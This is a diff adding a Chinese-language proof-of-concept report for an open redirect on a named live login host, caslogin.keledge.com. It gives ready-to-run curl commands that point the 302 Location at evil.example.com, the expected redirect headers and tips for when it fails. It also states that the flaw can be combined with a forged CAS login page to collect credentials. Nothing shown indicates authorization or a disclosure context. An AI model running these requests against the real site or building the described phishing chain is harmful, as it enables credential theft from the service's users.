@@ -1,0 +1,32 @@
+# caslogin.keledge.com 开放重定向（hostname/port/uri 未校验反射到 302 Location）
+
+## 前置条件
+- 目标：https://caslogin.keledge.com/
+- 无需任何认证、无需登录态
+- 可控参数：hostname / port / uri / orgId
+
+## 复现命令
+```bash
+# 默认 443
+curl -i "https://caslogin.keledge.com/?port=443&hostname=evil.example.com&uri=cas&orgId=977977"
+
+# 改端口（Location 从 https 变 http）
+curl -i "https://caslogin.keledge.com/?port=80&hostname=evil.example.com&uri=cas&orgId=977977"
+
+# uri 反射（路径/查询串注入）
+curl -i "https://caslogin.keledge.com/?port=443&hostname=evil.example.com&uri=cas%3Fx%3D&orgId=1"
+```
+
+## 判据
+- HTTP 302，Location 由参数拼出：
+  - port=443 → `Location: https://evil.example.com:443/cas/login?service=https%3A%2F%2Fcaslogin.keledge.com%2F%3F...`
+  - port=80  → `Location: http://evil.example.com:80/cas/login?service=...`
+  - uri=cas%3Fx%3D → `Location: .../cas?x=login`（uri 原样反射）
+- hostname 直接决定 302 目标域；orgId 不校验（orgId=1 仍重定向）。
+
+## 失败时的常见原因
+- 目标入口改版或增加白名单校验后，Location 不再跟随 hostname。
+- 必须打 caslogin 子域而非主站 www，主站可能无此拼接逻辑。
+
+## 价值
+开放重定向可组合伪造 CAS 登录页回收凭据，与 server-side request validation（SSRF）同源。
